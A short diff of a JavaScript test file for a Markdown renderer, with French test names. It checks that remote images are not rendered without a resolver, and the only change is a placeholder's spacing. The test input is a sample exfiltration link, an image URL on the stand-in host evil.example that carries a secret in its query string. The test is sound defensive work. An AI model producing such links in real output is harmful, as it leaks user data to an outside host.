@@ -39,7 +39,7 @@ describe('Markdown', () => {
   it("ne charge aucune image distante sans résolveur", () => {
     const html = render('![suivi](https://evil.example/p.png?secret=1)')
     expect(html).not.toContain('<img')
-    expect(html).toContain('[image : suivi]')
+    expect(html).toContain('[image: suivi]')
   })
 
   it("n'affiche que les images acceptées par le résolveur", () => {
